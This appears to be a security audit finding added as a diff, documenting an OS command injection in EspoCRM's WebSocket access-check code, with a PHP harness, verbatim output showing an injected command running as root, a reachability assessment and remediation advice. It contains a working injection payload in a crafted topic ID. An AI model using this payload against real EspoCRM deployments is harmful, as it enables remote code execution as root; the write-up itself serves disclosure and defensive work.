@@ -1,0 +1,107 @@
+L1 — OS command injection via the WebSocket access-check (Pusher.php Sink 1)
+Runtime proof of the injection mechanism. Date: 2026-12-01.
+
+GOAL
+----
+Decide whether the sequential str_replace + escapeshellarg loop in
+getAccessCheckCommandForTopic() (Pusher.php:262-270) can be made to build a
+shell string that executes an attacker-supplied OS command, when run through
+shell_exec() exactly as Pusher.php:123 does.
+
+WHY A PHP HARNESS (and not a full WebSocket client)
+---------------------------------------------------
+The vulnerable code is self-contained PHP string manipulation. The WebSocket
+daemon, ZeroMQ and the authenticated subscribe are only the REACHABILITY path
+to it; they do not participate in the injection itself. So the mechanism is
+proven by executing the exact vulnerable logic, verbatim, in the real PHP
+runtime. Reachability is assessed separately (see REACHABILITY below).
+
+The harness copies, line for line:
+  - getCategoryData()           Pusher.php:197-212
+  - getParamsFromTopicId()      Pusher.php:217-238
+  - getAccessCheckCommandForTopic() command-build loop  Pusher.php:262-270
+and the real metadata template from
+  application/Espo/Resources/metadata/app/webSocket.json  (recordUpdate):
+    paramList         = ["scope","id"]
+    accessCheckCommand= "AclCheck --userId=:userId --scope=:scope --id=:id --action=read"
+
+RUNTIME
+-------
+Executed inside the EspoCRM 9.0.0 deployment image (same PHP as the live site):
+  docker run --rm --entrypoint php espocrm/espocrm:9.0.0-apache -v
+  => PHP 8.3.16 (cli) (NTS)
+
+The real 'php command.php' console is replaced by the shell builtin 'true' so
+the harness runs with no side effects on any EspoCRM instance; everything to
+the right of it is parsed by /bin/sh exactly as it would be from shell_exec().
+
+OUTPUT (verbatim)
+-----------------
+===== BENIGN topic =====
+topicId   : recordUpdate.Account.5a1b2c3d
+command   : /usr/local/bin/php command.php AclCheck --userId='507f1f77bcf86cd799439011' --scope='Account' --id='5a1b2c3d' --action=read
+
+===== MALICIOUS topic (L1 PoC) =====
+topicId   : recordUpdate.:id.; id > /tmp/PWNED ; echo
+command   : /usr/local/bin/php command.php AclCheck --userId='507f1f77bcf86cd799439011' --scope=''; id > /tmp/PWNED ; echo '' --id='; id > /tmp/PWNED ; echo ' --action=read
+
+shell sees: true AclCheck --userId='507f1f77bcf86cd799439011' --scope=''; id > /tmp/PWNED ; echo '' --id='; id > /tmp/PWNED ; echo ' --action=read
+----- executing via shell_exec (exactly as Pusher.php:123 would) -----
+shell_exec returned: ' --id=; id > /tmp/PWNED ; echo  --action=read
+'
+/tmp/PWNED exists?  : YES -> INJECTED COMMAND RAN
+/tmp/PWNED contents : uid=0(root) gid=0(root) groups=0(root)
+
+ANALYSIS
+--------
+Attacker input:  topicId = "recordUpdate.:id.; id > /tmp/PWNED ; echo "
+  explode('.')  => ["recordUpdate", ":id", "; id > /tmp/PWNED ; echo "]
+  paramList     => scope = ":id",  id = "; id > /tmp/PWNED ; echo "
+isTopicAllowed() passes: category "recordUpdate" is in the allow-list (it only
+checks the first dot-separated segment, Pusher.php:279-284).
+
+Build loop (order scope, id, userId):
+  1. :scope -> escapeshellarg(":id") = ':id'
+       ... --scope=':id' --id=:id ...
+  2. :id   -> escapeshellarg("; id > /tmp/PWNED ; echo ") = '; id > /tmp/PWNED ; echo '
+       str_replace replaces BOTH ":id" occurrences, INCLUDING the one now sitting
+       inside the --scope quotes:
+       ... --scope=''; id > /tmp/PWNED ; echo '' --id='; id > /tmp/PWNED ; echo ' ...
+  3. :userId -> harmless alnum id.
+
+The shell reads --scope='' (empty), then ';' terminates the command, then
+`id > /tmp/PWNED` runs as a separate command. escapeshellarg quoted each value
+correctly in isolation; the ordering of the sequential str_replace rewrote the
+quoted scope value, breaking its quoting. => CWE-78 OS command injection.
+
+The written file contains uid=0(root): the WebSocket daemon (websocket.php)
+runs as root in the shipped image, so successful injection is RCE as root.
+
+REACHABILITY (assessed by reading config + image, not driven end-to-end)
+------------------------------------------------------------------------
+  - useWebSocket defaults to FALSE
+      (application/Espo/Resources/defaults/config.php:264). The access-check
+      shell_exec is only reached by the WebSocket daemon, which runs only when
+      this flag is on.
+  - The ZeroMQ PHP extension IS bundled in espocrm/espocrm:9.0.0-apache
+      (`php -m` lists `zmq`), so the daemon is fully runnable with no extra
+      install — enabling WebSocket is a supported one-toggle Settings change.
+  - Attacker must be an authenticated user (to pass onOpen auth and have a
+      userId) before issuing the malicious subscribe.
+
+What was NOT done: the full network path (enable WebSocket -> start websocket.php
+-> authenticated WAMP subscribe with the crafted topicId) was not driven. Only
+the injection mechanism was executed at runtime, in the deployment's PHP.
+
+CONCLUSION
+----------
+Real OS command injection (not a false positive). Mechanism reproduced at
+runtime in PHP 8.3.16. Exploitable by an authenticated user on any EspoCRM
+instance that has the (optional, supported) WebSocket feature enabled; impact
+is RCE as root.
+
+REMEDIATION
+-----------
+Build the command as an argv array (e.g. Symfony Process with an arguments
+array) so no shell parsing occurs, or reject topic params containing ':'. Do
+not rely on sequential str_replace + escapeshellarg.
